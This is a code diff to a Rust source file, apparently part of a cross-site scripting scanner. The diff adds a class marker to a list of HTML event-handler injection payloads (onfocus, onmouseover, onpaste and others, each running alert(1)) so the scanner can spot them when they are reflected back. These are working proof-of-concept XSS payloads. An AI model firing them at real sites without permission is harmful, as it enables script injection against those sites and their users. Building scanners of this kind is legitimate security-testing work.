@@ -48,25 +48,26 @@ const TAGS: &[&str] = &[
 ];
 
 /// Handlers that need no more than the element, which `{T}` stands for. The
-/// first two fire on their own.
+/// first two fire on their own. By its class one is found again that comes back
+/// written another way.
 const ON_ANY: &[&str] = &[
-    "<{T} oncontentvisibilityautostatechange=alert(1) style=display:block;content-visibility:auto>",
-    "<{T} onfocus=alert(1) autofocus tabindex=1>",
-    "<{T} onmouseover=alert(1)>x",
-    "<{T} onpointerenter=alert(1)>x",
-    "<{T} onpointermove=alert(1)>x",
-    "<{T} onpointerrawupdate=alert(1)>x",
-    "<{T} onclick=alert(1)>x",
-    "<{T} onpointerdown=alert(1)>x",
-    "<{T} ontouchstart=alert(1)>x",
-    "<{T} ondblclick=alert(1)>x",
-    "<{T} onauxclick=alert(1)>x",
-    "<{T} onwheel=alert(1)>x",
-    "<{T} onscrollend=alert(1) style=display:block;overflow:auto;height:9px>x<br><br>x",
-    "<{T} onkeydown=alert(1) contenteditable>x",
-    "<{T} onbeforeinput=alert(1) contenteditable>x",
-    "<{T} oncopy=alert(1)>x",
-    "<{T} onpaste=alert(1) contenteditable>x",
+    "<{T} oncontentvisibilityautostatechange=alert(1) style=display:block;content-visibility:auto class={CLASS}>",
+    "<{T} onfocus=alert(1) autofocus tabindex=1 class={CLASS}>",
+    "<{T} onmouseover=alert(1) class={CLASS}>x",
+    "<{T} onpointerenter=alert(1) class={CLASS}>x",
+    "<{T} onpointermove=alert(1) class={CLASS}>x",
+    "<{T} onpointerrawupdate=alert(1) class={CLASS}>x",
+    "<{T} onclick=alert(1) class={CLASS}>x",
+    "<{T} onpointerdown=alert(1) class={CLASS}>x",
+    "<{T} ontouchstart=alert(1) class={CLASS}>x",
+    "<{T} ondblclick=alert(1) class={CLASS}>x",
+    "<{T} onauxclick=alert(1) class={CLASS}>x",
+    "<{T} onwheel=alert(1) class={CLASS}>x",
+    "<{T} onscrollend=alert(1) style=display:block;overflow:auto;height:9px class={CLASS}>x<br><br>x",
+    "<{T} onkeydown=alert(1) contenteditable class={CLASS}>x",
+    "<{T} onbeforeinput=alert(1) contenteditable class={CLASS}>x",
+    "<{T} oncopy=alert(1) class={CLASS}>x",
+    "<{T} onpaste=alert(1) contenteditable class={CLASS}>x",
 ];
 
 /// Payloads, and the elements each one needs. Chrome runs all of them. A URL is
@@ -145,7 +146,9 @@ fn payloads_from(allowed: &[&str]) -> Vec<String> {
         .chain(["select", "textarea", "details", "video", "form", "body"])
         .find(has);
     if let Some(tag) = tag {
-        out.extend(ON_ANY.iter().map(|payload| payload.replace("{T}", tag)));
+        let on_tag =
+            |payload: &&str| crate::scanning::markers::fill_markers(&payload.replace("{T}", tag));
+        out.extend(ON_ANY.iter().map(on_tag));
     }
     out
 }
